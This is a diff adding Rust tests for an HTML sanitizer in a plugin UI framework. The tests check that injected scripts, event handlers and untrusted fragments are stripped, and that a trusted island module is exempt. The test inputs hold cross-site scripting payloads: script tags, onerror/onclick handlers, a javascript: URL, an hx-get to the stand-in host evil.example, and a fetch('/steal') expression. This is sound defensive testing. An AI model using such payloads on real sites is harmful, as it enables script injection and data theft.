@@ -245,3 +245,91 @@ fn set_brick_slot_and_clear_brick_slot_move_entries_and_emit_events() {
     assert_eq!(reverted.payload["previous_slot"], "BottomPanel");
     assert_eq!(reverted.payload["new_slot"], "LeftSidebar");
 }
+
+#[test]
+fn sanitize_strips_malicious_tags_and_attributes_and_preserves_safe_markup() {
+    let dirty = HtmlFragment::new(
+        r#"<div class="panel" style="color: red; position: fixed; padding: 4px" onerror="alert(1)" hx-get="https://evil.example/api" x-on:click="fetch('/steal')"><script>alert(1)</script><a href="javascript:alert(1)">bad</a><button hx-post="/commands/run" @click="runTool()">Run</button></div>"#,
+    );
+    let clean = HtmlFragment::sanitize(dirty).expect("sanitize should succeed");
+    let html = clean.html();
+    assert!(!html.contains("<script"), "script tag must be stripped: {html}");
+    assert!(!html.contains("onerror="), "event handler must be stripped: {html}");
+    assert!(!html.contains("javascript:"), "javascript: url must be stripped: {html}");
+    assert!(!html.contains("https://evil.example"), "external hx-get must be stripped: {html}");
+    assert!(!html.contains("position: fixed"), "disallowed style must be stripped: {html}");
+    assert!(!html.contains("fetch("), "denylisted alpine expr must be stripped: {html}");
+    assert!(html.contains("color: red"), "allowed style must remain: {html}");
+    assert!(html.contains("padding: 4px"), "allowed style must remain: {html}");
+    assert!(html.contains("hx-post=\"/commands/run\""), "safe hx-post must remain: {html}");
+    assert!(html.contains("@click=\"runTool()\""), "safe @click must remain: {html}");
+}
+
+#[test]
+fn slot_manager_sanitizes_brick_fragments_emits_event_and_exempts_islands() {
+    let bus = Arc::new(EventCommandBus::new());
+    let events: Arc<Mutex<Vec<BrickEvent>>> = Arc::new(Mutex::new(Vec::new()));
+    let events_c = Arc::clone(&events);
+    bus.subscribe(
+        "sanitizer-observer",
+        "brick:*",
+        Arc::new(move |ev| {
+            events_c.lock().unwrap().push(ev.clone());
+            Ok(())
+        }),
+    )
+    .unwrap();
+
+    let slots = SlotManager::with_bus(Arc::clone(&bus));
+    slots
+        .mount(
+            "@community/dirty",
+            UiSlot::LeftSidebar,
+            10,
+            Some("Dirty".into()),
+            Arc::new(|_| {
+                Ok(Some(HtmlFragment::new(
+                    r#"<div onclick="evil()"><script>x()</script><span>ok</span></div>"#,
+                )))
+            }),
+        )
+        .unwrap();
+    slots
+        .mount(
+            "@official/clean",
+            UiSlot::LeftSidebar,
+            20,
+            Some("Clean".into()),
+            Arc::new(|_| Ok(Some(HtmlFragment::new(r#"<div class="ok">clean</div>"#)))),
+        )
+        .unwrap();
+    slots
+        .mount_trusted(
+            "@official/island",
+            UiSlot::MainEditor,
+            10,
+            Some("Island".into()),
+            Arc::new(|_| {
+                Ok(Some(HtmlFragment::new(
+                    r#"<div id="cm-host"></div><script type="module" src="/bricks/island/index.js"></script>"#,
+                )))
+            }),
+        )
+        .unwrap();
+
+    let rendered = slots.render_slot(UiSlot::LeftSidebar).unwrap();
+    assert!(!rendered.html().contains("<script"));
+    assert!(!rendered.html().contains("onclick="));
+    assert!(rendered.html().contains("<span>ok</span>"));
+    assert!(rendered.html().contains("<div class=\"ok\">clean</div>"));
+
+    let island_rendered = slots.render_slot(UiSlot::MainEditor).unwrap();
+    assert!(island_rendered.html().contains("src=\"/bricks/island/index.js\""));
+
+    let evs = events.lock().unwrap();
+    let sanitized_ev = evs
+        .iter()
+        .find(|e| e.topic == "brick:sanitized")
+        .expect("expected brick:sanitized event");
+    assert_eq!(sanitized_ev.payload["brick_id"], "@community/dirty");
+}
